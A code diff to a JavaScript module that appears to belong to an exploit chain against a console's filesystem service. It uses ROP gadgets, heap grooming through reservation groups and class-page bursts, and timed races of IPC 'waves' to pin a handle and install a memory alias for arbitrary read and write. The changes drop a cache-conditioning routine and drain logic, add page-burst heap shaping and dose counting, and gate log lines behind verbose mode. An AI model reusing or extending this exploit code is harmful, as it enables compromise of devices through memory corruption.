@@ -1,9 +1,10 @@
 import coreRuntime, {waitMs} from "../runtime.mjs";
 import {log, verboseLog, isVerboseLogging} from "../logger.mjs";
-import {formatOpenFootprint, formatStepState, formatWarmupLine, formatWaveOutcome, formatWavePhaseLine, formatWaveStateLine, heapCounterAt} from "../log-format.mjs";
+import {formatOpenFootprint, formatStepState, formatWarmupLine, formatWaveOutcome, formatWaveStateLine} from "../log-format.mjs";
 import {isPathSafeHeader, stepCount} from "../helpers/alias-header.mjs";
 import {openReservationGroupCycle} from "../helpers/group-trace.mjs";
-import {runArrayClassDrain} from "./drain.mjs";
+import {alignClassPageBursts, openClassPageBurst,
+    releaseClassPageBurst, releaseClassPageBursts} from "../helpers/class-page.mjs";
 
 const {
     GADGET_MEMSET,
@@ -52,81 +53,12 @@ export async function openPrePinConditioning({config, pktBuf, rootSession}) {
     }
 
     const after = readAllocationCounters(rootSession, pktBuf);
-    await log("PRE-PIN: " + groups.length + " groups held" + formatOpenFootprint(before, after));
+
+    if (isVerboseLogging()) {
+        await verboseLog("PRE-PIN: " + groups.length + " groups held" + formatOpenFootprint(before, after));
+    }
 
     return {ok: true, skipped: false, groups, before, after};
-}
-
-/**
- * Read cache blocks through the storage handle the run already holds until the pool is small
- * enough that the alias readback lands on `target`.
- *
- * The handle pays its fixed first-read cost during setup, so each distinct block read here
- * costs exactly one block and no heap object is created. Blocks stay held while the handle
- * is open, and closing it returns every one of them.
- *
- * The dose is derived, not given: `freeBlocks - reserve - targetBlocks`. That keeps the
- * request inside the free pool by construction, so it can neither push the readback past the
- * target nor exhaust the pool, which would make the pool grow for good.
- *
- * @param {object} input Conditioning inputs.
- * @param {object} input.config Exploit configuration.
- * @param {bigint} input.pktBuf Scratch packet for the counter reads.
- * @param {bigint} input.readBuf Destination buffer for the block reads.
- * @param {number} input.rootSession Root fsp-srv session handle.
- * @param {number} input.storageHandle Held content storage handle to read through.
- * @param {number|null} input.target Wanted counter 3 at the readback, or null to do nothing.
- * @returns {object} Blocks read and the numbers behind the dose, or why none were.
- */
-export function conditionCacheBeforePin({config, pktBuf, readBuf, rootSession, storageHandle, target}) {
-    if (!Number.isInteger(target) || target < 0) {
-        return {ok: true, applied: 0, skipped: "schedule"};
-    }
-
-    if (!storageHandle) {
-        return {ok: true, applied: 0, skipped: "no-storage-handle"};
-    }
-
-    const before = readAllocationCounters(rootSession, pktBuf);
-
-    if (before === null) {
-        return {ok: true, applied: 0, skipped: "counters-unreadable"};
-    }
-
-    const blockBytes = config.CACHE_BLOCK_BYTES;
-    const stateBefore = heapCounterAt(before, 3);
-    const freeBlocks = stateBefore === null ? 0 : Math.floor(stateBefore / blockBytes);
-    const reserve = config.CONDITION_PIPELINE_BLOCKS;
-    const targetBlocks = Math.floor(target / blockBytes);
-    const wanted = freeBlocks - reserve - targetBlocks - config.CONDITION_READ_OVERHEAD_BLOCKS;
-
-    if (wanted <= 0) {
-        return {ok: true, applied: 0, skipped: "already-at-target", freeBlocks, reserve, targetBlocks, stateBefore};
-    }
-
-    /*
-     * One handle carries a bounded number of blocks. Reaching the target from a pool larger
-     * than that needs a second handle, which this phase does not open, so the shortfall is
-     * reported rather than forced: forcing it would grow the pool.
-     */
-    const cap = config.CONDITION_MAX_BLOCKS_PER_STORAGE;
-    const planned = Math.min(wanted, cap);
-    let applied = 0;
-
-    for (let block = 0; block < planned; block++) {
-        const read = ipcStorageRead(storageHandle, block * blockBytes, 16, readBuf);
-
-        if (!read || read.error !== 0) {
-            return {ok: true, applied, skipped: "read-error", stateBefore};
-        }
-
-        applied++;
-    }
-
-    const after = readAllocationCounters(rootSession, pktBuf);
-
-    return {ok: true, applied, planned, wanted, capped: wanted > cap, freeBlocks, reserve, targetBlocks,
-        stateBefore, stateAfter: after === null ? null : heapCounterAt(after, 3)};
 }
 
 // ----- Candidate storage and cache alias (S13 and S14) -----
@@ -143,8 +75,6 @@ export async function prepareCandidateStorage({
     pktBuf,
     rootSession,
     storageHandle,
-    handleResources,
-    onDrainSummary,
     workerStateSafe
 }) {
     let candidateHandle = 0;
@@ -154,12 +84,10 @@ export async function prepareCandidateStorage({
     let aliasControlHex = "";
     let allocationCost = null;
     let openCounters = null;
-    let drain = null;
     let readbackBaselines = null;
     let baselinesCounters = null;
 
     if (candidateReady && workerStateSafe) {
-        // Baseline read: one full cache block from offset 0 on the original storage.
         const controlBuf = allocPage(config.CONTROL_SIZE + 0x2000);
         call_rop(GADGET_MEMSET, controlBuf, 0xA5n, BigInt(config.CONTROL_SIZE));
         const controlRead = ipcStorageRead(storageHandle, 0, config.CONTROL_SIZE, controlBuf);
@@ -168,7 +96,6 @@ export async function prepareCandidateStorage({
             controlHex = helpers.readHexBytes(controlBuf, 16);
         }
 
-        // Compare the alias target with the baseline on the original storage.
         const aliasBuf = allocPage(0x1000);
         call_rop(GADGET_MEMSET, aliasBuf, 0xA5n, 16n);
         const aliasRead = ipcStorageRead(storageHandle, config.ALIAS_OFFSET, 16, aliasBuf);
@@ -186,19 +113,6 @@ export async function prepareCandidateStorage({
                 failureReason = "baseline-offsets-not-distinct";
             }
 
-            candidateReady = false;
-        }
-    }
-
-    const drainEnabled = config.DRAIN_MODE === "strict" || config.DRAIN_MODE === "best-effort" ||
-        config.DRAIN_MODE === "transient" || config.DRAIN_MODE === "held";
-
-    if (candidateReady && workerStateSafe && drainEnabled) {
-        drain = await runArrayClassDrain({config, drainStorages: handleResources.drainStorages,
-            onSummary: onDrainSummary, pktBuf, rootSession});
-
-        if (!drain.ok && config.DRAIN_MODE === "strict") {
-            failureReason = "drain-" + drain.verdict;
             candidateReady = false;
         }
     }
@@ -289,21 +203,9 @@ export async function prepareCandidateStorage({
         failureReason = "candidate-prime-read-failed";
     }
 
-    if (config.DRAIN_MODE === "transient" && handleResources.drainStorages.length > 0) {
-        let releasedStorages = 0;
-
-        while (handleResources.drainStorages.length > 0) {
-            closeHandle(handleResources.drainStorages.pop());
-            releasedStorages++;
-        }
-
-        // This precedes core.js's candidate OPEN lines; heap state after release is the intended observation.
-        await log("DRAIN: released " + releasedStorages + " storages before the copy waves.");
-    }
-
     return {ok: true, candidateReady, candidateHandle, primeHex,
         candidateReadPending: deferredPrimeRead, controlHex,
-        aliasControlHex, readbackBaselines, baselinesCounters, allocationCost, openCounters, drain, failureReason};
+        aliasControlHex, readbackBaselines, baselinesCounters, allocationCost, openCounters, failureReason};
 }
 
 /**
@@ -326,17 +228,14 @@ export function prepareDirectAliasState(config) {
 }
 
 /**
- * Create and qualify the pin before the candidate storage exists. The candidate's
- * cache entry is allocated afterward, and every copy wave reuses this handle with
- * `cmd 1009`.
+ * Create and qualify the pin before the candidate storage exists. The candidate's cache entry
+ * is allocated afterward, and every copy wave reuses this handle with `cmd 1009`.
  *
- * A pin wave is also a wave: the dirty write, reservation release and path copy
- * churn the allocator. The warm-up schedule adds measured allocator churn before the
- * candidate opens; retain it as a tunable because the limited A/B runs do not establish
- * a minimum count that preserves alias success.
+ * A pin wave is also a wave: the dirty write, reservation release and path copy churn the
+ * allocator. The warm-up schedule adds measured allocator churn before the candidate opens.
  *
- * Returns the waves it spent and whether the pin qualified; the caller decides what
- * an unqualified pin means for the rest of the attempt.
+ * Returns the waves it spent and whether the pin qualified; the caller decides what an
+ * unqualified pin means for the rest of the attempt.
  */
 export async function installDirectPin({
     config,
@@ -391,31 +290,6 @@ export async function installDirectPin({
      * PINNING_ALLOCATION_BYTES.
      */
     if (config.DIRECT_PIN_IN_WAVE === false) {
-        /*
-         * The pin wave releases its 59-object group just before W9 opens the pin. Arm 2
-         * replays that order without the wave: open the group, release it, then open the
-         * pin. The group's 3 pages are back in the buddy before the candidate, which is the
-         * class-13 actor that can place the candidate's 3-page slab.
-         */
-        if (config.DIRECT_PIN_GROUP_RELEASE === true) {
-            const group = openReservationGroupCycle({
-                config,
-                label: "pin-group-sequential",
-                pktBuf,
-                rootSession
-            });
-
-            if (group?.ok !== true) {
-                return {ok: false, pinHandle: 0, pinFirstWaveQualified: false,
-                    wavesJoined: 0, wavesStarted: 0, workerStateSafe: true,
-                    pinWaves: 0, warmupWaves: 0, waves: 0, diagnostics: null,
-                    stateAfter: null, failureReason: "pin-group-open-failed"};
-            }
-
-            closeReservationGroup(group, true, pktBuf);
-            await verboseLog("PIN GROUP: released 59 reservations before the pin open.");
-        }
-
         const beforePin = readAllocationCounters(rootSession, pktBuf);
 
         pinHandle = openContentStorage(rootSession);
@@ -458,23 +332,10 @@ export async function installDirectPin({
             warmupSpent++;
         }
 
-        const pinLabel = createPinThisWave ? "pin" : "warmup";
-        const pinIndex = createPinThisWave ? pinWaves : warmupSpent;
-
-        if (config.WAVE_PHASE_MARKERS) {
-            await verboseLog(formatWavePhaseLine(pinLabel, pinIndex, "start"));
-        }
-
-        if (config.PIN_SKIP_DIRTY_WRITE === true) {
-            if (config.WAVE_PHASE_MARKERS) {
-                await verboseLog(formatWavePhaseLine(pinLabel, pinIndex, "dirty-skipped"));
-            }
-        } else if (!writeDirtyData(savedHandle, dirtyFilePath, config.DIRTY_FILE_SIZE,
-                                   dirtyWriteBuf, dirtyWritePkt)) {
+        if (!writeDirtyData(savedHandle, dirtyFilePath, config.DIRTY_FILE_SIZE,
+                            dirtyWriteBuf, dirtyWritePkt)) {
             failureReason = "dirty-write-failed";
             break;
-        } else if (config.WAVE_PHASE_MARKERS) {
-            await verboseLog(formatWavePhaseLine(pinLabel, pinIndex, "dirty-written"));
         }
 
         resetWaveState(waveData.frames, waveData.backups, REQ,
@@ -513,32 +374,11 @@ export async function installDirectPin({
                 BigInt(triggerHandle));
         write32(pinPkt + 0x18n, BigInt(createPinThisWave ? 200 : 1009));
 
-        if (config.WAVE_PHASE_MARKERS) {
-            await verboseLog(formatWavePhaseLine(pinLabel, pinIndex, "group-held"));
-        }
-
-        /*
-         * The bottleneck ablation changes only the pin wave's read size, not the packet
-         * shape: REQ[1] carries the size in its B descriptor and in the SFCI. The copy waves
-         * run after this call, so the full size is restored before they see the packet.
-         */
-        const pinBottleneckSkipped = config.PIN_SKIP_BOTTLENECK === true;
-
-        if (pinBottleneckSkipped) {
-            write32(REQ[1] + 8n, 0x100n);
-            write32(REQ[1] + 0x38n, 0x100n);
-        }
-
         const pinRoles = Array.isArray(config.PIN_WORKER_ROLES) && config.PIN_WORKER_ROLES.length
             ? config.PIN_WORKER_ROLES : config.workerRoles;
         const wave = executeWave(waveData.frames, rawScheduling,
                                  workerResources, gates, sendIndices,
                                  pinRoles);
-
-        if (pinBottleneckSkipped) {
-            write32(REQ[1] + 8n, BigInt(config.WAVE_READ_SIZE));
-            write32(REQ[1] + 0x38n, BigInt(config.WAVE_READ_SIZE));
-        }
 
         if (wave.started === pinRoles.length) {
             wavesStarted++;
@@ -579,8 +419,7 @@ export async function installDirectPin({
 
         /*
          * Only the wave that creates the pin measures its cost. A warm-up wave reports
-         * `persistentBytes: null`, so taking its diagnostics overwrote the measurement and
-         * every run with warm-up waves logged `Pin:` without `cost=`.
+         * `persistentBytes: null`, so its diagnostics must not overwrite the measurement.
          */
         if (result.pinDiagnostics?.created) {
             diagnostics = result.pinDiagnostics;
@@ -610,10 +449,12 @@ export async function installDirectPin({
             ? result.pinFirstWaveQualified === true
             : result.window === true;
 
-        await verboseLog(formatWaveStateLine(createPinThisWave ? "pin" : "warmup",
-                                             createPinThisWave ? pinWaves : warmupSpent,
-                                             pinWaveAccepted, result.rejections,
-                                             result.counterVector, formatWaveOutcome(result)));
+        if (isVerboseLogging()) {
+            await verboseLog(formatWaveStateLine(createPinThisWave ? "pin" : "warmup",
+                                                 createPinThisWave ? pinWaves : warmupSpent,
+                                                 pinWaveAccepted, result.rejections,
+                                                 result.counterVector, formatWaveOutcome(result)));
+        }
 
         /* A pin that answered but missed its window cannot anchor the later copies. */
         if (!pinFirstWaveQualified && pinHandle) {
@@ -632,11 +473,9 @@ export async function installDirectPin({
 
         /*
          * A pin wave that leaves every counter exactly where the previous one found it will
-         * repeat itself: same reservations, same pin open, same release. The retry is not free
-         * (a 7 MiB dirty write and a full wave of exposure each time), and the user logs show a
-         * console where all five waves produced byte-identical vectors and the same rejection.
-         * One repeat is allowed, because a frozen vector does not prove the timing is frozen and
-         * the window is a timing measurement the counters cannot see.
+         * repeat itself: same reservations, same pin open, same release. One repeat is allowed,
+         * because a frozen vector does not prove the timing is frozen and the window is a timing
+         * measurement the counters cannot see.
          */
         const pinState = pinStateKey(result.counterVector);
 
@@ -652,8 +491,12 @@ export async function installDirectPin({
 
         if (frozenPinWaves >= config.PIN_FROZEN_WAVE_REPEATS) {
             failureReason = "pin-state-frozen";
-            await verboseLog("PIN: this wave left the heap counters of the previous one unchanged, " +
-                "so the next wave would repeat the same state; stopping the pin phase here.");
+
+            if (isVerboseLogging()) {
+                await verboseLog("PIN: this wave left the heap counters of the previous one unchanged, " +
+                    "so the next wave would repeat the same state; stopping the pin phase here.");
+            }
+
             break;
         }
 
@@ -663,7 +506,9 @@ export async function installDirectPin({
     const pinReady = pinFirstWaveQualified && !failureReason;
 
     if (warmupSpent > 0 && warmupStart && warmupEnd) {
-        await verboseLog(formatWarmupLine(warmupSpent, warmupStart, warmupEnd));
+        if (isVerboseLogging()) {
+            await verboseLog(formatWarmupLine(warmupSpent, warmupStart, warmupEnd));
+        }
     }
 
     return {ok: pinReady, pinHandle, pinFirstWaveQualified,
@@ -697,14 +542,13 @@ export function pinStateKey(counterVector) {
 }
 
 /**
- * S14: copy the candidate into the cache alias, one nul-write step at a time. A
- * step is accepted when a single wave stays inside its window, holds enough of
- * the field in cache, and changes no path it should not.
+ * S14: copy the candidate into the cache alias, one nul-write step at a time. A step is accepted
+ * when a single wave stays inside its window, holds enough of the field in cache, and changes no
+ * path it should not.
  *
- * `copy` is the address bag the caller already built. It carries the packets,
- * the wave layout and the analysis subset, so this step never needs a second bag.
- * `waveState` carries the counters and worker verdict from the pin and warm-up
- * waves. The candidate already exists, and the copy waves reuse the qualified pin.
+ * `copy` is the address bag the caller already built, carrying the packets, the wave layout and
+ * the analysis subset. `waveState` carries the counters and worker verdict from the pin and
+ * warm-up waves.
  */
 export async function installCacheAlias({
     config,
@@ -717,7 +561,6 @@ export async function installCacheAlias({
     candidateReadPending = false,
     candidateReadBuf = 0,
     renamePathBuffers = null,
-    reportProgress = null,
     shouldStop = null
 }) {
     const {
@@ -766,10 +609,23 @@ export async function installCacheAlias({
     let canaryFlipWaves = 0;
     let canaryTypeFlipWaves = 0;
     let canaryReadFailWaves = 0;
+    /*
+     * What the guards actually held, counted per wave for the burst sweep. A wave is free to
+     * under-deliver its dose without failing a gate, and fewer chunks put the copy buffer farther
+     * from the array: that wave's short says nothing about the run size.
+     */
+    const doseCounters = {waves: 0, full: 0};
     let copyStepsCompleted = 0;
     let copyStepsExpected = 0;
     let copyEndState = null;
     let copyFailureReason = null;
+    /*
+     * Pages charged for the burst arm (config `BURST_PAGE_SCHEDULE`). Held for the whole copy
+     * phase and released before this function returns, so attempt N+1 sees the heap it was
+     * calibrated on.
+     */
+    let classPageBursts = [];
+    let classPageReady = true;
     const copyStepFailures = [];
     const copyFailureCounts = Object.create(null);
 
@@ -788,11 +644,53 @@ export async function installCacheAlias({
     }
 
     /*
+     * Charge the class-2 pages the arm asks for before the first reservation group opens.
+     *
+     * The group's class-13 slab is three pages, the same shape as the free run under the array,
+     * so a group opened while that run is whole can carve it and give it back on release, which
+     * is the three-page run the calibrated aim assumes. One page held first makes the run two
+     * pages, and a three-page slab no longer fits in it. Holding from before the first group
+     * also covers the case where the release never returns pages at all (ALLOC-09): the page is
+     * off the heap either way.
+     *
+     * Placed after the candidate is open on purpose: a page charged before it would move the
+     * descriptor array itself, while here the run below it shrinks.
+     */
+    const burstTarget = Number(config.CLASS_PAGE_BURST_PAGES) || 0;
+
+    if (burstTarget > 0 || classPageBursts.length > 0) {
+        const burstOpen = index => openClassPageBurst({rootSession, pktBuf,
+            label: "copy-class-page-" + String(index + 1)});
+        const aligned = alignClassPageBursts({held: classPageBursts, target: burstTarget,
+            open: burstOpen, release: burst => releaseClassPageBurst(burst, pktBuf)});
+
+        classPageBursts = aligned.held;
+
+        if (aligned.ok !== true) {
+            classPageReady = false;
+            copyFailureReason = "class-page-" + String(aligned.error);
+            noteCopyFailure(copyFailureReason);
+            await log("CLASS PAGE: refusing the copy phase, " + String(aligned.error) +
+                " · held=" + classPageBursts.length);
+        } else {
+            const charges = classPageBursts.map(burst => "0x" +
+                (Number.isSafeInteger(burst.charged) ? Number(burst.charged).toString(16) : "?"));
+
+            if (isVerboseLogging()) {
+                await verboseLog("CLASS PAGE: target=" + burstTarget + " held=" +
+                    classPageBursts.length + " opened=" + aligned.opened +
+                    " released=" + aligned.released + " charged=[" + charges.join(",") + "]");
+            }
+        }
+    }
+
+    /*
      * A pending in-wave read stands in for the prime bytes: the entry exists as soon as the
      * candidate storage is open, and the read that proves it runs inside the first wave.
      */
     if (hasCacheAliasPrerequisites(workerStateSafe, candidateHandle,
-                                   primeHex || candidateReadPendingState, stoppedByUser)) {
+                                   primeHex || candidateReadPendingState, stoppedByUser) &&
+        classPageReady) {
 
         /*
          * The 18-byte leak prefix is the alias offset as 8 bytes little-endian, the
@@ -849,21 +747,11 @@ export async function installCacheAlias({
                     !stoppedByUser && !shouldStop?.(); waveAttempt++) {
                     stepAttempts++;
 
-                    const copyLabel = (stepIdx + 1) + "/" + steps.length;
-
-                    if (config.WAVE_PHASE_MARKERS) {
-                        await verboseLog(formatWavePhaseLine(copyLabel, stepAttempts, "start"));
-                    }
-
                     if (!writeDirtyData(savedHandle, dirtyFilePath, config.DIRTY_FILE_SIZE,
                                         dirtyWriteBuf, dirtyWritePkt)) {
                         stepHardFailure = "dirty-write-failed";
                         noteCopyFailure(stepHardFailure);
                         allStepsOk = false; break;
-                    }
-
-                    if (config.WAVE_PHASE_MARKERS) {
-                        await verboseLog(formatWavePhaseLine(copyLabel, stepAttempts, "dirty-written"));
                     }
 
                     resetWaveState(waveData.frames, waveData.backups, REQ,
@@ -902,12 +790,19 @@ export async function installCacheAlias({
                         }
                     }
 
-                    if (config.WAVE_PHASE_MARKERS) {
-                        await verboseLog(formatWavePhaseLine(copyLabel, stepAttempts, "group-held"));
-                    }
-
                     prepareReleaseRequest(REQ[9], waveData.frames,
                                           sendIndices, group);
+
+                    /*
+                     * One line per step says which shape ran. Queued without an await, because a
+                     * microtask between the group and the wave is what the group trace refuses to pay.
+                     */
+                    if (isVerboseLogging()) {
+                        verboseLog("Copy group: step " + (stepIdx + 1) + "/" + steps.length +
+                            (stepAttempts > 1 ? " retries on" : " opens") +
+                            " its own group and releases it.").catch(() => {});
+                    }
+
                     write64(frameArgSlot(waveData.frames[12].frame,
                                          waveData.frames[12].count, sendIndices[12], 0),
                             BigInt(triggerHandle));
@@ -1005,15 +900,17 @@ export async function installCacheAlias({
                                                         wave, waveData, group, createPinThisWave,
                                                         {...analysis, pinHandle, pinFirstWaveQualified,
                                                             renamePathBuffers, renameInputBefore,
-                                                            expectedWorkers});
+                                                            expectedWorkers,
+                                                            sendIndices: sendIndices});
                     pinHandle = wResult.pinHandle;
                     pinFirstWaveQualified = wResult.pinFirstWaveQualified;
 
-                    const releaseWasSent = roleSendCode(waveData.frames, 9,
-                                                        sendIndices[9]) === 0;
+                    const releaseWasSent = roleSendCode(waveData.frames, 9, sendIndices[9]) === 0;
+
                     closeReservationGroup(group, !releaseWasSent, pktBuf);
 
                     copyWavesTotal++;
+                    recordDoseDelivery(wResult.dose, doseCounters);
                     stepLastState = wResult.counterVector?.after || stepLastState;
                     copyEndState = wResult.counterVector?.after || copyEndState;
                     trackRange(stepMarginRange, wResult.marginUsRaw);
@@ -1085,33 +982,30 @@ export async function installCacheAlias({
                         }
                     }
 
-                    await verboseLog(formatWaveStateLine((stepIdx + 1) + "/" + steps.length, stepAttempts, accepted,
-                                                         wResult.rejections, wResult.counterVector,
-                                                         formatWaveOutcome(wResult)));
+                    if (isVerboseLogging()) {
+                        await verboseLog(formatWaveStateLine((stepIdx + 1) + "/" + steps.length, stepAttempts, accepted,
+                                                             wResult.rejections, wResult.counterVector,
+                                                             formatWaveOutcome(wResult)));
+                    }
 
                     if (stepHardFailure) {
                         allStepsOk = false;
                         break;
                     }
 
-                    if (reportProgress && accepted) {
-                        if (!isVerboseLogging()) {
-                            await reportProgress("Memory alias progress: copy step " +
-                                (stepIdx + 1) + "/" + steps.length + " complete after " + stepAttempts + " waves.");
-                        }
-                    } else if (reportProgress && !stepProgressReported &&
+                    if (!accepted && !stepProgressReported &&
                         stepAttempts >= stepProgressThreshold) {
-                        await reportProgress("Memory alias progress: copy step " +
-                            (stepIdx + 1) + "/" + steps.length + " is still searching after " + stepAttempts + "/" +
-                            config.MAX_COPY_WAVES_PER_STEP + " waves.");
-                        await verboseLog("Memory alias diagnostics: copy step " +
-                            (stepIdx + 1) + "/" + steps.length + " after " +
-                            stepAttempts + " waves" + formatCopyWaveDiagnostics(stepGateFailures, stepShapeMissing,
-                                                                                stepMarginRange, stepCacheRange,
-                                                                                stepPathReplyFailures,
-                                                                                stepSendFailures) + " · rejects: window=" + stepWindowFail +
-                            ", cache=" + stepPreLow + ", changed-path=" +
-                            stepPathMiss + formatStepState(stepLastState) + ".");
+                        if (isVerboseLogging()) {
+                            await verboseLog("Memory alias diagnostics: copy step " +
+                                (stepIdx + 1) + "/" + steps.length + " after " +
+                                stepAttempts + " waves" + formatCopyWaveDiagnostics(stepGateFailures, stepShapeMissing,
+                                                                                    stepMarginRange, stepCacheRange,
+                                                                                    stepPathReplyFailures,
+                                                                                    stepSendFailures) + " · rejects: window=" + stepWindowFail +
+                                ", cache=" + stepPreLow + ", changed-path=" +
+                                stepPathMiss + formatStepState(stepLastState) + ".");
+                        }
+
                         stepProgressReported = true;
                     }
 
@@ -1139,9 +1033,13 @@ export async function installCacheAlias({
 
                 if (stoppedByUser && !stepConfirmed) {
                     allStepsOk = false;
-                    await verboseLog("Memory alias stopped during step " +
-                        (stepIdx + 1) + "/" + steps.length + " after " +
-                        stepAttempts + " waves.");
+
+                    if (isVerboseLogging()) {
+                        await verboseLog("Memory alias stopped during step " +
+                            (stepIdx + 1) + "/" + steps.length + " after " +
+                            stepAttempts + " waves.");
+                    }
+
                     break;
                 }
 
@@ -1167,22 +1065,29 @@ export async function installCacheAlias({
                         attempts: stepAttempts, windowRejects: stepWindowFail,
                         preReleaseRejects: stepPreLow, pathMismatches: stepPathMiss,
                         reason: stepFailureReason});
-                    await verboseLog("Memory alias step " +
-                        (stepIdx + 1) + "/" + steps.length + " rejected after " + stepAttempts + " waves: window=" +
-                        stepWindowFail + ", cache=" + stepPreLow + ", changed-path=" + stepPathMiss +
-                        formatCopyWaveDiagnostics(stepGateFailures,
-                                                  stepShapeMissing, stepMarginRange, stepCacheRange,
-                                                  stepPathReplyFailures,
-                                                  stepSendFailures) + formatStepState(stepLastState) + ".");
+
+                    if (isVerboseLogging()) {
+                        await verboseLog("Memory alias step " +
+                            (stepIdx + 1) + "/" + steps.length + " rejected after " + stepAttempts + " waves: window=" +
+                            stepWindowFail + ", cache=" + stepPreLow + ", changed-path=" + stepPathMiss +
+                            formatCopyWaveDiagnostics(stepGateFailures,
+                                                      stepShapeMissing, stepMarginRange, stepCacheRange,
+                                                      stepPathReplyFailures,
+                                                      stepSendFailures) + formatStepState(stepLastState) + ".");
+                    }
+
                     allStepsOk = false; break;
                 }
 
                 copyStepsCompleted++;
-                await verboseLog("Memory alias step " +
-                    (stepIdx + 1) + "/" + steps.length + " accepted after " +
-                    stepAttempts + " waves" + formatAcceptedCopyWaveDetails(acceptedResult) +
-                    formatCopyStepRejections(stepAttempts, stepGateFailures,
-                                             stepShapeMissing, stepPathReplyFailures) + ".");
+
+                if (isVerboseLogging()) {
+                    await verboseLog("Memory alias step " +
+                        (stepIdx + 1) + "/" + steps.length + " accepted after " +
+                        stepAttempts + " waves" + formatAcceptedCopyWaveDetails(acceptedResult) +
+                        formatCopyStepRejections(stepAttempts, stepGateFailures,
+                                                 stepShapeMissing, stepPathReplyFailures) + ".");
+                }
 
                 if (stoppedByUser) {
                     allStepsOk = false;
@@ -1207,10 +1112,37 @@ export async function installCacheAlias({
     analysis.pinHandle = pinHandle;
     analysis.pinFirstWaveQualified = pinFirstWaveQualified;
 
+    /*
+     * A successful alias hands its held pages to the caller: the address-header copies run during
+     * discovery and need the geometry those pages create. Releasing here would give them one more
+     * page in the run, which moves the descriptor array by 0x1000 (ALIAS-46).
+     */
+    const classPageBurstsHeld = classPageBursts.length;
+    let heldBursts = [];
+
+    if (aliasInstalled && !stoppedByUser) {
+        heldBursts = classPageBursts;
+    } else {
+        const released = releaseClassPageBursts(classPageBursts, pktBuf);
+
+        for (let index = 0; index < released.transports.length; index++) {
+            if (released.transports[index] !== 0) {
+                if (isVerboseLogging()) {
+                    await verboseLog("CLASS PAGE: release " + String(index + 1) +
+                        " transport=0x" + hex32(released.transports[index]));
+                }
+            }
+        }
+    }
+
+    classPageBursts = [];
+
     return {ok: true, aliasInstalled, candidateCacheNeedsRetirement,
         copyStepsCompleted, copyStepsExpected, copyWavesTotal, canaryFlipWaves,
         canaryTypeFlipWaves, canaryReadFailWaves,
-        copyEndState, copyFailureReason,
+        doseWaves: doseCounters.waves, doseFullWaves: doseCounters.full,
+        copyEndState, copyFailureReason, heldBursts,
+        classPageBurstTarget: burstTarget, classPageBurstsHeld,
         copyFailureCounts, copyStepFailures, wavesJoined, wavesStarted, copyGroupDelta,
         workerStateSafe, stoppedByUser, pinHandle, pinFirstWaveQualified,
         primeHex: candidatePrimeHex};
@@ -1310,7 +1242,27 @@ function recordSendFailures(sendFailures, sendCodes, config) {
     }
 }
 
-/** Keep the running minimum and maximum of one sample series. */
+/**
+ * Count what the guards actually held on one copy wave.
+ *
+ * A wave whose guards did not all stay in flight places its buffer farther from the array, so its
+ * short proves nothing about the run. The attempt only earns a proof from a wave that carried the
+ * full dose, which is why the two counts travel instead of a boolean.
+ */
+function recordDoseDelivery(dose, counters) {
+    const guardCount = Number(dose?.guardCount);
+
+    if (!Number.isSafeInteger(guardCount) || guardCount <= 0) {
+        return;
+    }
+
+    counters.waves++;
+
+    if (Number(dose.liveCount) >= guardCount) {
+        counters.full++;
+    }
+}
+
 function trackRange(range, value) {
     if (!Number.isFinite(value)) {
         return;
@@ -1328,18 +1280,6 @@ function trackRange(range, value) {
 function hasCacheAliasPrerequisites(workerStateSafe, candidateHandle,
                                     primeReady, stoppedByUser) {
     return workerStateSafe && candidateHandle && primeReady && !stoppedByUser;
-}
-
-export function createAliasStatusMessage(alias) {
-    if (alias?.aliasInstalled) {
-        return "MEMORY ALIAS INSTALLED";
-    }
-
-    if (alias?.copyStepsCompleted) {
-        return "Memory alias installation is incomplete.";
-    }
-
-    return "Memory alias could not be installed.";
 }
 
 function formatAcceptedCopyWaveDetails(result) {
@@ -1367,11 +1307,9 @@ function formatAcceptedCopyWaveDetails(result) {
 }
 
 /**
- * Why the waves this step did not use were thrown away. A step that needed one wave
- * and a step that needed three read the same in the log, while the copy plan loses
- * about half its waves to rejects; the gate counters are already collected per step,
- * so the reason is free to show. Kept on one short line: the detailed histogram stays
- * on the diagnostics path.
+ * Why the waves this step did not use were thrown away. The copy plan loses about half its waves
+ * to rejects, and the gate counters are already collected per step, so the reason is free to
+ * show on one short line.
  */
 function formatCopyStepRejections(attempts, gateFailures, shapeMissing, pathReplyFailures) {
     const parts = [];
